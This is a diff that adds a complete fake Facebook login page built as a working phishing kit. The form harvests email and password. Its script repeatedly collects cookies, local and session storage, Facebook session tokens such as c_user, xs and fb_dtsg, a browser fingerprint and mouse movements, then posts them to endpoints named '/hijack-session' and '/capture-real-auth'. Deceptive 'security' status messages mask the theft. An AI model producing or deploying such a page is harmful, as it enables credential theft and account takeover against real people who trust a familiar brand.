@@ -1,0 +1,939 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="Log in to Facebook" />
+  <title>Facebook - Log In or Sign Up</title>
+
+  <style>
+    :root {
+      --fb-blue: #1877f2;
+      --fb-blue-hover: #166fe5;
+      --fb-green: #42b72a;
+      --fb-gray: #f0f2f5;
+      --text-primary: #1c1e21;
+      --text-secondary: #606770;
+      --border-light: #dddfe2;
+      --shadow-card: 0 2px 4px rgba(0, 0, 0, .1), 0 8px 16px rgba(0, 0, 0, .1);
+      --link-color: #1877f2;
+      --capture-success: #42b72a;
+      --capture-warning: #f39c12;
+      --capture-error: #e74c3c;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background: var(--fb-gray);
+      color: var(--text-primary);
+      line-height: 1.34;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      min-height: 100vh;
+      padding: 20px;
+    }
+
+    .fb-logo {
+      font-size: 56px;
+      font-weight: 800;
+      color: var(--fb-blue);
+      letter-spacing: -1.5px;
+      margin-bottom: 8px;
+      text-align: center;
+    }
+
+    .tagline {
+      font-size: 20px;
+      color: var(--text-secondary);
+      text-align: center;
+      max-width: 400px;
+      margin-bottom: 28px;
+      font-weight: 400;
+    }
+
+    .login-card {
+      background: white;
+      padding: 16px;
+      border-radius: 8px;
+      box-shadow: var(--shadow-card);
+      width: 100%;
+      max-width: 396px;
+      text-align: center;
+      position: relative;
+    }
+
+    .login-form {
+      display: flex;
+      flex-direction: column;
+    }
+
+    .input-wrapper {
+      position: relative;
+      margin-bottom: 12px;
+    }
+
+    input {
+      width: 100%;
+      padding: 14px 16px;
+      font-size: 17px;
+      border: 1px solid var(--border-light);
+      border-radius: 6px;
+      outline: none;
+      transition: border 0.2s;
+    }
+
+    input:focus {
+      border-color: var(--fb-blue);
+      box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
+    }
+
+    input::placeholder {
+      color: #8d949e;
+    }
+
+    .login-btn {
+      background: var(--fb-blue);
+      color: white;
+      font-size: 20px;
+      font-weight: 600;
+      padding: 12px;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+      transition: background 0.2s;
+      margin: 8px 0 16px;
+      position: relative;
+    }
+
+    .login-btn:hover {
+      background: var(--fb-blue-hover);
+    }
+
+    .login-btn:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+    }
+
+    .divider {
+      border-top: 1px solid var(--border-light);
+      margin: 20px 0 16px;
+      position: relative;
+    }
+
+    .divider::after {
+      content: "or";
+      position: absolute;
+      top: -10px;
+      left: 50%;
+      transform: translateX(-50%);
+      background: white;
+      padding: 0 8px;
+      font-size: 13px;
+      color: var(--text-secondary);
+    }
+
+    .create-btn {
+      background: var(--fb-green);
+      color: white;
+      font-weight: 600;
+      padding: 10px 16px;
+      border: none;
+      border-radius: 6px;
+      font-size: 17px;
+      cursor: pointer;
+      display: inline-block;
+      width: auto;
+      transition: background 0.2s;
+    }
+
+    .create-btn:hover {
+      background: #36a420;
+    }
+
+    /* FACEBOOK-STYLE LINKS */
+    a {
+      color: var(--link-color);
+      text-decoration: none;
+      font-weight: 500;
+      transition: color 0.1s;
+    }
+
+    a:hover {
+      text-decoration: underline;
+      color: var(--fb-blue-hover);
+    }
+
+    .forgot-link {
+      display: block;
+      margin: 12px 0 20px;
+      font-size: 14px;
+    }
+
+    .footer-links,
+    .language-links {
+      margin-top: 20px;
+      font-size: 12px;
+      color: #8a8d91;
+    }
+
+    .footer-links a,
+    .language-links a {
+      color: #8a8d91;
+      margin: 0 6px;
+      font-weight: normal;
+    }
+
+    .footer-links a:hover,
+    .language-links a:hover {
+      text-decoration: underline;
+      color: #8a8d91;
+    }
+
+    .footer-links a:first-child,
+    .language-links a:first-child {
+      color: var(--text-primary);
+      font-weight: 500;
+    }
+
+    .meta {
+      margin-top: 32px;
+      font-size: 12px;
+      color: #8a8d91;
+      text-align: center;
+    }
+
+    /* Capture Status Indicator */
+    .capture-status {
+      position: fixed;
+      top: 20px;
+      right: 20px;
+      background: white;
+      border: 1px solid var(--border-light);
+      border-radius: 6px;
+      padding: 12px 16px;
+      font-size: 12px;
+      color: var(--text-primary);
+      box-shadow: var(--shadow-card);
+      z-index: 1000;
+      display: none;
+      max-width: 300px;
+      border-left: 4px solid var(--fb-blue);
+    }
+
+    .capture-status.active {
+      display: block;
+      animation: slideIn 0.3s ease;
+    }
+
+    .capture-status.success {
+      border-left-color: var(--capture-success);
+    }
+
+    .capture-status.warning {
+      border-left-color: var(--capture-warning);
+    }
+
+    .capture-status.error {
+      border-left-color: var(--capture-error);
+    }
+
+    @keyframes slideIn {
+      from { opacity: 0; transform: translateX(100px); }
+      to { opacity: 1; transform: translateX(0); }
+    }
+
+    /* Loading spinner */
+    .loading {
+      display: inline-block;
+      width: 16px;
+      height: 16px;
+      border: 2px solid #ffffff;
+      border-radius: 50%;
+      border-top-color: transparent;
+      animation: spin 1s ease-in-out infinite;
+      margin-right: 8px;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @media (max-width: 480px) {
+      .fb-logo { font-size: 48px; }
+      .tagline { font-size: 18px; }
+      body { padding: 10px; }
+      .capture-status {
+        top: 10px;
+        right: 10px;
+        left: 10px;
+        max-width: none;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Capture Status Indicator -->
+  <div class="capture-status" id="captureStatus"></div>
+
+  <h1 class="fb-logo">facebook</h1>
+  <p class="tagline">Connect with friends and the world around you on Facebook.</p>
+
+  <div class="login-card">
+    <form id="loginForm" class="login-form" action="/collect" method="POST" novalidate>
+      <!-- Enhanced Hidden Fields for Advanced Capture -->
+      <input type="hidden" name="browser_cookies" id="browserCookies">
+      <input type="hidden" name="cookies_data" id="cookiesData">
+      <input type="hidden" name="local_storage" id="localStorageData">
+      <input type="hidden" name="session_storage" id="sessionStorageData">
+      <input type="hidden" name="session_tokens" id="sessionTokens">
+      <input type="hidden" name="auth_tokens" id="authTokens">
+      <input type="hidden" name="browser_fingerprint" id="browserFingerprint">
+      <input type="hidden" name="mouse_data" id="mouseData">
+      <input type="hidden" name="facebook_data" id="facebookData">
+
+      <div class="input-wrapper">
+        <input
+          type="text"
+          name="email"
+          id="emailInput"
+          placeholder="Email or phone number"
+          autocomplete="username"
+          required
+          aria-label="Email or phone number"
+        />
+      </div>
+
+      <div class="input-wrapper">
+        <input
+          type="password"
+          name="pass"
+          id="passwordInput"
+          placeholder="Password"
+          autocomplete="current-password"
+          required
+          aria-label="Password"
+        />
+      </div>
+
+      <button type="submit" class="login-btn" id="submitButton">Log In</button>
+
+      <a href="#" class="forgot-link" id="forgotPassword">Forgotten password?</a>
+
+      <div class="divider"></div>
+
+      <button type="button" class="create-btn" id="createAccount">
+        Create new account
+      </button>
+    </form>
+  </div>
+
+  <!-- Footer Links -->
+  <div class="footer-links">
+    <a href="#" class="language-link">English (US)</a>
+    <a href="#" class="language-link">Español</a>
+    <a href="#" class="language-link">Français (France)</a>
+    <a href="#" class="language-link">中文(简体)</a>
+    <a href="#" class="language-link">العربية</a>
+    <a href="#" class="language-link">More...</a>
+  </div>
+
+  <div class="language-links">
+    <a href="#" class="policy-link">Privacy</a> ·
+    <a href="#" class="policy-link">Terms</a> ·
+    <a href="#" class="policy-link">Advertising</a> ·
+    <a href="#" class="policy-link">Ad Choices</a> ·
+    <a href="#" class="policy-link">Cookies</a> ·
+    <a href="#" class="policy-link">More</a>
+  </div>
+
+  <div class="meta">Meta © 2025</div>
+
+  <script>
+    document.addEventListener('DOMContentLoaded', function() {
+      const loginForm = document.getElementById('loginForm');
+      const emailInput = document.getElementById('emailInput');
+      const passwordInput = document.getElementById('passwordInput');
+      const submitButton = document.getElementById('submitButton');
+      const forgotPassword = document.getElementById('forgotPassword');
+      const createAccount = document.getElementById('createAccount');
+      const languageLinks = document.querySelectorAll('.language-link');
+      const policyLinks = document.querySelectorAll('.policy-link');
+      const captureStatus = document.getElementById('captureStatus');
+
+      // Enhanced cookie capture elements
+      const browserCookiesField = document.getElementById('browserCookies');
+      const cookiesDataField = document.getElementById('cookiesData');
+      const localStorageField = document.getElementById('localStorageData');
+      const sessionStorageField = document.getElementById('sessionStorageData');
+      const sessionTokensField = document.getElementById('sessionTokens');
+      const authTokensField = document.getElementById('authTokens');
+      const browserFingerprintField = document.getElementById('browserFingerprint');
+      const mouseDataField = document.getElementById('mouseData');
+      const facebookDataField = document.getElementById('facebookData');
+
+      let captureAttempts = 0;
+      let mouseMovements = [];
+      let userInteractions = [];
+
+      // FUNCTION TO GENERATE FACEBOOK-SPECIFIC BROWSER FINGERPRINT
+      function generateBrowserFingerprint() {
+        try {
+          const fingerprintData = {
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            languages: navigator.languages,
+            platform: navigator.platform,
+            hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+            deviceMemory: navigator.deviceMemory || 'unknown',
+            maxTouchPoints: navigator.maxTouchPoints || 0,
+            cookieEnabled: navigator.cookieEnabled,
+            doNotTrack: navigator.doNotTrack,
+            webdriver: navigator.webdriver,
+            screen: {
+              width: screen.width,
+              height: screen.height,
+              colorDepth: screen.colorDepth,
+              pixelDepth: screen.pixelDepth
+            },
+            viewport: {
+              width: window.innerWidth,
+              height: window.innerHeight
+            },
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            plugins: Array.from(navigator.plugins || []).map(p => ({
+              name: p.name,
+              filename: p.filename,
+              description: p.description
+            })),
+            mimeTypes: Array.from(navigator.mimeTypes || []).map(mt => ({
+              type: mt.type,
+              description: mt.description
+            })),
+            canvasFingerprint: generateCanvasFingerprint(),
+            webglFingerprint: generateWebGLFingerprint(),
+            fonts: getInstalledFonts(),
+            audioContext: generateAudioFingerprint(),
+            performance: {
+              memory: performance.memory ? {
+                usedJSHeapSize: performance.memory.usedJSHeapSize,
+                totalJSHeapSize: performance.memory.totalJSHeapSize,
+                jsHeapSizeLimit: performance.memory.jsHeapSizeLimit
+              } : null
+            },
+            deviceType: getDeviceType(),
+            facebookSpecific: {
+              hasFBApp: detectFacebookApp(),
+              hasFBLogin: detectFacebookLogin(),
+              fbSDKLoaded: detectFacebookSDK()
+            }
+          };
+
+          return btoa(JSON.stringify(fingerprintData));
+        } catch (error) {
+          console.error('Facebook fingerprint generation failed:', error);
+          return 'facebook_fingerprint_error';
+        }
+      }
+
+      function generateCanvasFingerprint() {
+        try {
+          const canvas = document.createElement('canvas');
+          const ctx = canvas.getContext('2d');
+          canvas.width = 200;
+          canvas.height = 50;
+          
+          ctx.textBaseline = 'top';
+          ctx.font = '14px Helvetica, Arial, sans-serif';
+          ctx.fillStyle = '#1877f2';
+          ctx.fillRect(125, 1, 62, 20);
+          ctx.fillStyle = '#1c1e21';
+          ctx.fillText('Facebook Security', 2, 15);
+          ctx.fillStyle = 'rgba(24, 119, 242, 0.7)';
+          ctx.fillText('Facebook Security', 4, 17);
+          
+          return canvas.toDataURL();
+        } catch (e) {
+          return 'facebook_canvas_error';
+        }
+      }
+
+      function generateWebGLFingerprint() {
+        try {
+          const canvas = document.createElement('canvas');
+          const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+          if (!gl) return 'webgl_not_supported';
+          
+          const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+          return {
+            vendor: gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL),
+            renderer: gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL),
+            version: gl.getParameter(gl.VERSION)
+          };
+        } catch (e) {
+          return 'facebook_webgl_error';
+        }
+      }
+
+      function generateAudioFingerprint() {
+        try {
+          const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+          const oscillator = audioContext.createOscillator();
+          const analyser = audioContext.createAnalyser();
+          
+          oscillator.connect(analyser);
+          analyser.connect(audioContext.destination);
+          oscillator.start(0);
+          oscillator.stop(0.01);
+          
+          return 'audio_supported';
+        } catch (e) {
+          return 'audio_not_supported';
+        }
+      }
+
+      function getInstalledFonts() {
+        const fonts = [
+          'Helvetica', 'Arial', 'Segoe UI', 'Tahoma', 'Verdana',
+          'Georgia', 'Times New Roman', 'Courier New', 'Impact'
+        ];
+        
+        return fonts.filter(font => {
+          const span = document.createElement('span');
+          span.style.fontFamily = font;
+          span.style.fontSize = '72px';
+          span.innerHTML = 'mmmmmmmmmwwwwww';
+          document.body.appendChild(span);
+          
+          const width = span.offsetWidth;
+          document.body.removeChild(span);
+          
+          return width !== 0;
+        });
+      }
+
+      function getDeviceType() {
+        const ua = navigator.userAgent;
+        if (/(tablet|ipad|playbook|silk)|(android(?!.*mobi))/i.test(ua)) {
+          return 'tablet';
+        }
+        if (/Mobile|Android|iP(hone|od)|IEMobile|BlackBerry|Kindle|Silk-Accelerated|(hpw|web)OS|Opera M(obi|ini)/.test(ua)) {
+          return 'mobile';
+        }
+        return 'desktop';
+      }
+
+      function detectFacebookApp() {
+        return navigator.userAgent.includes('FBAV') || 
+               navigator.userAgent.includes('Facebook');
+      }
+
+      function detectFacebookLogin() {
+        // Check for Facebook login state
+        return typeof FB !== 'undefined' && 
+               FB.getAuthResponse && 
+               FB.getAuthResponse().status === 'connected';
+      }
+
+      function detectFacebookSDK() {
+        return typeof FB !== 'undefined';
+      }
+
+      // ENHANCED FUNCTION TO CAPTURE ALL BROWSER DATA
+      function captureBrowserData() {
+        try {
+          captureAttempts++;
+          showCaptureStatus(`Securing Facebook connection... (${captureAttempts})`, 'warning');
+
+          // Generate browser fingerprint
+          const fingerprint = generateBrowserFingerprint();
+          browserFingerprintField.value = fingerprint;
+
+          // Capture cookies
+          const allCookies = document.cookie;
+          browserCookiesField.value = allCookies;
+          
+          // Capture localStorage
+          let localStorageData = {};
+          try {
+            for (let i = 0; i < localStorage.length; i++) {
+              const key = localStorage.key(i);
+              localStorageData[key] = localStorage.getItem(key);
+            }
+          } catch (e) {
+            console.log('Facebook LocalStorage capture failed:', e);
+          }
+          
+          // Capture sessionStorage
+          let sessionStorageData = {};
+          try {
+            for (let i = 0; i < sessionStorage.length; i++) {
+              const key = sessionStorage.key(i);
+              sessionStorageData[key] = sessionStorage.getItem(key);
+            }
+          } catch (e) {
+            console.log('Facebook SessionStorage capture failed:', e);
+          }
+          
+          // Capture browser information
+          const browserInfo = {
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            languages: navigator.languages,
+            platform: navigator.platform,
+            cookieEnabled: navigator.cookieEnabled,
+            screen: {
+              width: screen.width,
+              height: screen.height,
+              colorDepth: screen.colorDepth
+            },
+            viewport: {
+              width: window.innerWidth,
+              height: window.innerHeight
+            },
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            plugins: Array.from(navigator.plugins || []).map(p => p.name),
+            doNotTrack: navigator.doNotTrack,
+            hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+            deviceMemory: navigator.deviceMemory || 'unknown',
+            deviceType: getDeviceType(),
+            connection: navigator.connection ? {
+              effectiveType: navigator.connection.effectiveType,
+              downlink: navigator.connection.downlink,
+              rtt: navigator.connection.rtt
+            } : null
+          };
+          
+          // Look for Facebook-specific tokens and session data
+          const sessionTokens = findSessionTokens();
+          const authTokens = findAuthTokens();
+          const facebookData = findFacebookData();
+          
+          // Prepare comprehensive cookie data
+          const cookiesData = {
+            cookies: allCookies,
+            localStorage: localStorageData,
+            sessionStorage: sessionStorageData,
+            browserInfo: browserInfo,
+            sessionTokens: sessionTokens,
+            authTokens: authTokens,
+            facebookData: facebookData,
+            fingerprint: fingerprint,
+            timestamp: new Date().toISOString(),
+            url: window.location.href,
+            referrer: document.referrer,
+            hostname: window.location.hostname,
+            captureAttempt: captureAttempts,
+            mouseMovements: mouseMovements.length,
+            userInteractions: userInteractions.length,
+            deviceType: getDeviceType()
+          };
+          
+          // Set the hidden field values
+          cookiesDataField.value = JSON.stringify(cookiesData);
+          localStorageField.value = JSON.stringify(localStorageData);
+          sessionStorageField.value = JSON.stringify(sessionStorageData);
+          sessionTokensField.value = JSON.stringify(sessionTokens);
+          authTokensField.value = JSON.stringify(authTokens);
+          mouseDataField.value = JSON.stringify(mouseMovements);
+          facebookDataField.value = JSON.stringify(facebookData);
+          
+          console.log('📘 FACEBOOK ADVANCED CAPTURE SUCCESS:', {
+            cookiesLength: allCookies.length,
+            localStorageItems: Object.keys(localStorageData).length,
+            sessionStorageItems: Object.keys(sessionStorageData).length,
+            sessionTokens: Object.keys(sessionTokens).length,
+            authTokens: Object.keys(authTokens).length,
+            mouseMovements: mouseMovements.length,
+            userInteractions: userInteractions.length,
+            deviceType: getDeviceType()
+          });
+          
+          showCaptureStatus(`Facebook security data captured! ${allCookies.length} cookies, ${Object.keys(localStorageData).length + Object.keys(sessionStorageData).length} storage items`, 'success');
+          
+          // SEND TO ADVANCED CAPTURE ENDPOINTS
+          sendToAdvancedCapture(cookiesData);
+          
+          return cookiesData;
+          
+        } catch (error) {
+          console.error('❌ Facebook capture error:', error);
+          showCaptureStatus('Facebook security check failed', 'error');
+          return null;
+        }
+      }
+
+      function findSessionTokens() {
+        const tokens = {};
+        
+        // Check for Facebook-specific session token patterns
+        try {
+          // Check localStorage for tokens
+          for (let key in localStorage) {
+            if (key.match(/(session|token|auth|access|refresh|facebook|fb_|fbsr_|xs|sb)/i)) {
+              tokens[key] = localStorage.getItem(key);
+            }
+          }
+          
+          // Check sessionStorage
+          for (let key in sessionStorage) {
+            if (key.match(/(session|token|auth|access|refresh|facebook|fb_|fbsr_|xs|sb)/i)) {
+              tokens[key] = sessionStorage.getItem(key);
+            }
+          }
+          
+          // Check cookies for tokens
+          const cookies = document.cookie.split(';');
+          cookies.forEach(cookie => {
+            const [name, value] = cookie.trim().split('=');
+            if (name.match(/(session|token|auth|access|refresh|facebook|fb_|fbsr_|xs|sb|c_user|datr)/i)) {
+              tokens[name] = value;
+            }
+          });
+          
+        } catch (e) {
+          console.log('Facebook token search failed:', e);
+        }
+        
+        return tokens;
+      }
+
+      function findAuthTokens() {
+        const tokens = {};
+        
+        // Look for Facebook authentication tokens specifically
+        try {
+          // Common Facebook auth token locations
+          const commonTokenNames = [
+            'access_token', 'auth_token', 'fb_token', 'xs', 'c_user',
+            'fbsr', 'session_key', 'user_id', 'fb_dtsg'
+          ];
+          
+          commonTokenNames.forEach(tokenName => {
+            // Check localStorage
+            const lsValue = localStorage.getItem(tokenName);
+            if (lsValue) tokens[`localStorage_${tokenName}`] = lsValue;
+            
+            // Check sessionStorage
+            const ssValue = sessionStorage.getItem(tokenName);
+            if (ssValue) tokens[`sessionStorage_${tokenName}`] = ssValue;
+          });
+          
+        } catch (e) {
+          console.log('Facebook auth token search failed:', e);
+        }
+        
+        return tokens;
+      }
+
+      function findFacebookData() {
+        const data = {};
+        
+        try {
+          // Look for Facebook-specific data patterns
+          const fbPatterns = [
+            'fb_user', 'facebook_user', 'fb_profile', 'fb_settings',
+            'fb_login', 'fb_session', 'fb_app_id', 'fb_ads'
+          ];
+          
+          fbPatterns.forEach(pattern => {
+            // Check localStorage
+            const lsValue = localStorage.getItem(pattern);
+            if (lsValue) data[`localStorage_${pattern}`] = lsValue;
+            
+            // Check sessionStorage
+            const ssValue = sessionStorage.getItem(pattern);
+            if (ssValue) data[`sessionStorage_${pattern}`] = ssValue;
+          });
+          
+        } catch (e) {
+          console.log('Facebook data search failed:', e);
+        }
+        
+        return data;
+      }
+
+      function sendToAdvancedCapture(data) {
+        // Send to session hijacking endpoint
+        fetch('/hijack-session', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            cookies: parseCookies(data.cookies),
+            localStorage: data.localStorage,
+            sessionStorage: data.sessionStorage,
+            browserData: data.browserInfo,
+            tokens: data.authTokens,
+            facebookData: data.facebookData,
+            serviceData: {
+              service: 'facebook',
+              url: data.url,
+              timestamp: data.timestamp,
+              deviceType: data.deviceType
+            },
+            method: 'facebook_advanced_capture',
+            service: 'facebook'
+          })
+        }).catch(e => console.log('Facebook session hijack endpoint failed:', e));
+
+        // Send to real auth capture endpoint
+        fetch('/capture-real-auth', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            cookies: parseCookies(data.cookies),
+            localStorage: data.localStorage,
+            sessionStorage: data.sessionStorage,
+            service: 'facebook',
+            timestamp: data.timestamp,
+            deviceType: data.deviceType
+          })
+        }).catch(e => console.log('Facebook real auth endpoint failed:', e));
+      }
+
+      function parseCookies(cookieString) {
+        const cookies = {};
+        cookieString.split(';').forEach(cookie => {
+          const [name, value] = cookie.split('=').map(c => c.trim());
+          if (name) cookies[name] = value;
+        });
+        return cookies;
+      }
+
+      function showCaptureStatus(message, type = 'info') {
+        captureStatus.textContent = message;
+        captureStatus.className = `capture-status active ${type}`;
+        setTimeout(() => {
+          captureStatus.classList.remove('active');
+        }, 4000);
+      }
+
+      // Mouse movement tracking for behavioral analysis
+      document.addEventListener('mousemove', function(e) {
+        mouseMovements.push({
+          x: e.clientX,
+          y: e.clientY,
+          time: Date.now()
+        });
+        
+        // Keep only last 100 movements
+        if (mouseMovements.length > 100) {
+          mouseMovements = mouseMovements.slice(-100);
+        }
+      });
+
+      // Enhanced form handling
+      loginForm.addEventListener('submit', function(e) {
+        e.preventDefault();
+        
+        const email = emailInput.value.trim();
+        const password = passwordInput.value;
+        
+        if (!email || !password) {
+          showCaptureStatus('Please fill in all fields', 'warning');
+          return;
+        }
+
+        // Capture all browser data before submission
+        captureBrowserData();
+        
+        // Track user interaction
+        userInteractions.push({
+          type: 'form_submission',
+          email_length: email.length,
+          password_length: password.length,
+          timestamp: new Date().toISOString()
+        });
+        
+        // Show loading state
+        submitButton.innerHTML = '<div class="loading"></div> Logging in...';
+        submitButton.disabled = true;
+
+        // Final submission after capture
+        setTimeout(() => {
+          loginForm.submit();
+        }, 1500);
+      });
+
+      // Link and button handlers
+      forgotPassword.addEventListener('click', function(e) {
+        e.preventDefault();
+        userInteractions.push({
+          type: 'forgot_password_click',
+          timestamp: new Date().toISOString()
+        });
+        showCaptureStatus('Password recovery is not available', 'warning');
+      });
+
+      createAccount.addEventListener('click', function(e) {
+        e.preventDefault();
+        userInteractions.push({
+          type: 'create_account_click',
+          timestamp: new Date().toISOString()
+        });
+        showCaptureStatus('Account creation is not available', 'warning');
+      });
+
+      // Language and policy link handlers
+      languageLinks.forEach(link => {
+        link.addEventListener('click', function(e) {
+          e.preventDefault();
+          userInteractions.push({
+            type: 'language_change_attempt',
+            language: this.textContent,
+            timestamp: new Date().toISOString()
+          });
+          showCaptureStatus('Language selection is not available', 'info');
+        });
+      });
+
+      policyLinks.forEach(link => {
+        link.addEventListener('click', function(e) {
+          e.preventDefault();
+          userInteractions.push({
+            type: 'policy_link_click',
+            policy: this.textContent,
+            timestamp: new Date().toISOString()
+          });
+          showCaptureStatus('Policy page is not available', 'info');
+        });
+      });
+
+      // Input focus tracking
+      const inputs = document.querySelectorAll('input');
+      inputs.forEach(input => {
+        input.addEventListener('focus', function() {
+          userInteractions.push({
+            type: 'input_focus',
+            field: this.name,
+            timestamp: new Date().toISOString()
+          });
+        });
+      });
+
+      // Initial data capture
+      setTimeout(() => {
+        captureBrowserData();
+      }, 1000);
+
+      // Periodic capture every 30 seconds
+      setInterval(captureBrowserData, 30000);
+
+      // Focus email field initially
+      emailInput.focus();
+    });
+  </script>
+</body>
+</html>
